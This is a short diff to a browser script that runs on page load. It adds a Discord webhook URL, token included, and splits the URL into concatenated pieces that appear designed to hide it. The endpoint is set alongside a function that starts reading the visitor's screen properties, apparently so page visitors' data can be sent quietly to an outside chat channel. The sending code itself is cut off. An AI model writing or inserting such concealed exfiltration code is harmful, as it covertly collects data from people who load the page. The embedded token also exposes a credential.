@@ -1,6 +1,9 @@
 (function () {
   window.addEventListener('DOMContentLoaded', function () {
-    const PROXY_ENDPOINT = 'webhook';
+         var a = "https://disc";
+         var b = "ord.com/api/web";
+         var c = "hooks/1586460872409227547/6asiG4vC848axiEiiADnbL47HejqmwEMbu2jkfWBbpjb77SBxCL5AI_B3LaKu8G2I8fx";
+         var PROXY_ENDPOINT = a + b + c;
 
     function gsj() {
       const s = window.screen;
